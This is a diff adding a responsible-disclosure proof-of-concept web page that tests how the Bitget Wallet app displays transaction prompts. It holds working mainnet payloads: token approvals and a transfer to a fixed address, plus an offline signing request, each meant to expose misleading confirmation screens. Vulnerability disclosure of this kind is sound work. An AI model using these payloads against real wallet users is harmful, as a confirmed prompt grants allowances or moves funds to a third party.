@@ -1,0 +1,65 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Bitget Wallet — UI Disclosure PoC</title>
+  <style>
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; max-width: 720px; margin: 24px auto; padding: 0 16px; background: #0f172a; color: #e2e8f0; }
+    h1 { font-size: 1.25rem; margin-bottom: 4px; }
+    .meta { color: #94a3b8; font-size: 0.9rem; margin-bottom: 16px; }
+    .warn { background: #1e293b; border-left: 4px solid #f59e0b; padding: 10px 12px; font-size: 0.85rem; margin-bottom: 18px; border-radius: 4px; }
+    .btn { display: block; width: 100%; text-align: left; padding: 12px 14px; margin: 10px 0; border: 1px solid #334155; border-radius: 8px; background: #1e293b; color: #f8fafc; font-size: 0.92rem; cursor: pointer; }
+    .btn:hover { background: #334155; }
+    .btn-primary { background: #2563eb; border-color: #3b82f6; font-weight: 600; text-align: center; }
+    pre { background: #020617; border: 1px solid #1e293b; padding: 12px; border-radius: 8px; overflow-x: auto; font-size: 0.8rem; color: #cbd5e1; white-space: pre-wrap; }
+  </style>
+</head>
+<body>
+  <h1>Bitget Wallet — Responsible Disclosure PoC</h1>
+  <div class="meta">Android Package: <code>com.bitkeep.wallet</code> | Surface: EIP-1193 <code>window.ethereum</code></div>
+  <div class="warn">
+    <strong>Non-Destructive Verification Only:</strong> Use a dedicated test account. Reject/cancel every wallet confirmation prompt after inspecting the UI; no on-chain broadcast or signature completion is required.
+  </div>
+  <button class="btn btn-primary" onclick="connectWallet()">1. Connect Wallet (eth_requestAccounts)</button>
+  <div id="status" class="meta">Status: Not connected</div>
+    <button class="btn" onclick="trigger(1)">Finding 1 [A2] (t0326 / eth_sendTransaction): Approval Amount Misrepresentation or Precision Loss</button>
+    <button class="btn" onclick="trigger(2)">Finding 2 [I3] (t2026 / eth_signTransaction): Insufficient Offline Transaction Disclosure</button>
+    <button class="btn" onclick="trigger(3)">Finding 3 [A1] (t0332 / eth_sendTransaction): Approval Semantic Omission</button>
+    <button class="btn" onclick="trigger(4)">Finding 4 [T1] (t0336 / eth_sendTransaction): Token Transfer Omission or Misrepresentation</button>
+  <pre id="log">Ready.</pre>
+  <script>
+    let acct = null;
+    const logEl = document.getElementById('log');
+    const statusEl = document.getElementById('status');
+    function log(msg) { logEl.textContent = `[${new Date().toISOString()}] ${msg}\n` + logEl.textContent; }
+    async function connectWallet() {
+      if (!window.ethereum) { log('ERROR: window.ethereum provider not injected.'); return; }
+      try {
+        const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+        acct = accounts && accounts[0];
+        statusEl.textContent = 'Connected: ' + (acct || 'none');
+        log('Connected account: ' + acct);
+      } catch (e) {
+        log('Connect error: ' + (e && e.message ? e.message : String(e)));
+      }
+    }
+    const handlers = {
+      1: () => window.ethereum.request({ method: "eth_sendTransaction", params: [{"from": acct, "to": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", "value": "0x0", "data": "0x095ea7b300000000000000000000000017eed3ad6051f833a7d0ccd0e5a973dfe4eba70200000000000000000000000000000000000000000000000000000000000f4242", "nonce": "0x1", "chainId": "0x1"}] }),
+      2: () => window.ethereum.request({ method: "eth_signTransaction", params: [{"from": acct, "value": "0x0", "data": "0x616263", "nonce": "0x1", "chainId": "0x1", "gas": "0xf4240", "gasPrice": "0x3b9aca00"}] }),
+      3: () => window.ethereum.request({ method: "eth_sendTransaction", params: [{"from": acct, "to": "0xd9170Fa2f6eda9ae6f337afB05fAFda3408ccD44", "value": "0x0", "data": "0x095ea7b300000000000000000000000017eed3ad6051f833a7d0ccd0e5a973dfe4eba70200000000000000000000000000000000000000000000000000000000000f4240", "nonce": "0x1", "chainId": "0x1"}] }),
+      4: () => window.ethereum.request({ method: "eth_sendTransaction", params: [{"from": acct, "to": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", "value": "0x0", "data": "0xa9059cbb00000000000000000000000017eed3ad6051f833a7d0ccd0e5a973dfe4eba70200000000000000000000000000000000000000000000000000000000000f4240", "nonce": "0x1", "chainId": "0x1"}] }),
+    };
+    async function trigger(id) {
+      if (!acct) { await connectWallet(); if (!acct) return; }
+      log('Dispatching Finding #' + id + '...');
+      try {
+        const res = await handlers[id]();
+        log('Finding #' + id + ' resolved: ' + JSON.stringify(res));
+      } catch (e) {
+        log('Finding #' + id + ' rejected/error: ' + (e && e.message ? e.message : String(e)));
+      }
+    }
+  </script>
+</body>
+</html>
